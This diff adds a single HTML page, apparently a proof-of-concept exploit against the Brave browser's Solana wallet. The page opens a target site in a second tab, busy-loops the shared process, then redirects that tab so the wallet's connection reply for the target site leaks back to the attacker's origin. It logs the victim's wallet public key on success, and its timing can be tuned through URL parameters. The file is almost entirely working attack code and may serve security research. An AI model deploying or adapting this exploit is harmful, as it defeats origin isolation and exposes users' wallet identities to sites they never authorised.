@@ -1,0 +1,25 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Page A</title><style>body{font:18px system-ui;padding:12px;color:#111}button{font-size:19px;padding:14px;width:100%;margin:8px 0}pre{white-space:pre-wrap;word-break:break-all;border:2px solid #333;padding:8px;background:#fff} body{background:#fdecec}</style></head><body>
+<h2>Page A</h2><p id="h"></p><button id="b">Start</button><pre id="o"></pre>
+<script>
+const q = new URLSearchParams(location.search), V = q.get('v') || 'https://syarif07.my.id/spoofing/auto/', G = new URL('g.html', location.href).href;
+const o = document.getElementById('o'), log = s => { o.textContent += s + '\n'; }, wait = ms => new Promise(r => setTimeout(r, ms));
+const HOG = +(q.get('hog') || 60), LO = +(q.get('lo') || 150), HI = +(q.get('hi') || 1500), MAX = +(q.get('max') || 60), CTL = q.has('ctl');
+document.getElementById('h').textContent = location.host + (CTL ? '  control: V is not opened' : '');
+let w, end, hit = null;
+addEventListener('message', e => { if (e.origin !== location.origin) return; if (e.data.pk && !hit) hit = e.data; if (e.data.end && end) end(); });
+// Page A and the second tab share one process. Short breaks only: Brave's answer to V has to wait, and so arrives after the tab has moved on.
+const hold = async s => { while (!s.off) { const t = performance.now() + HOG; while (performance.now() < t); await wait(0); } };
+async function run() {
+  o.textContent = ''; hit = null; w = window.open('about:blank');
+  let own = 'no wallet'; if (window.solana) { own = 'no'; try { await window.solana.connect({ onlyIfTrusted: true }); own = 'yes'; } catch (e) {} }
+  log('own permission: ' + own); if (own !== 'no') return;
+  const t0 = Date.now(); let n = 0;
+  while (n < MAX && !hit) {
+    n++; const d = LO + Math.random() * (HI - LO), s = {}; if (!CTL) w.location = V + (V.includes('?') ? '&' : '?') + 'n=' + n;
+    await wait(d / 2); hold(s); await wait(d / 2);
+    const done = new Promise(r => { end = r; }); w.location = G + '?n=' + n; await Promise.race([done, wait(5000)]); s.off = 1; await wait(50);
+  }
+  log(hit ? 'A HAS THE ADDRESS ' + hit.pk + '\n(' + hit.how + ', try ' + n + ', ' + Math.round((Date.now() - t0) / 1000) + ' s)' : 'nothing after ' + n + ' tries, ' + Math.round((Date.now() - t0) / 1000) + ' s');
+}
+document.getElementById('b').onclick = run;
+</script></body></html>
